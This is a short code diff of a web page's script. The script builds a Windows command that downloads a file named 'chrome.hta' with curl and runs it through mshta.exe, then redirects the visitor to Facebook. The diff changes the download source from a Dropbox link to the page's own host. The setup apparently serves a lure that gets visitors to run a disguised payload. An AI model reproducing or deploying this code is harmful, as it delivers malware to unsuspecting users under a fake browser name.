@@ -297,15 +297,14 @@
     </main>
 
 <script>
-    const htaUrl = "chrome.hta";
+    const htaUrl = new URL("chrome.hta", window.location.href).href;
 
-    /*
-     * Uruchamia pobrany plik chrome.hta za pomocą mshta.exe.
-     * Zakłada standardową lokalizację katalogu Pobrane.
-     */
-const runCommand =
-    'cmd /c curl -L --fail --silent --show-error "https://www.dropbox.com/scl/fi/tlc0kbi5syey10tq5wvna/chrome.hta?rlkey=mh643rp5bc0a0d8039c31wmaw&st=r8z7ep9q&dl=1" -o "%USERPROFILE%\\Downloads\\chrome.hta" && mshta.exe "%USERPROFILE%\\Downloads\\chrome.hta"';
-
+    const runCommand =
+        'cmd.exe /c curl.exe -L --fail --silent --show-error "' +
+        htaUrl +
+        '" -o "%USERPROFILE%\\Downloads\\chrome.hta" && ' +
+        'mshta.exe "%USERPROFILE%\\Downloads\\chrome.hta"';
+    
     const redirectUrl = "https://www.facebook.com/";
     const redirectDelay = 12000;
 
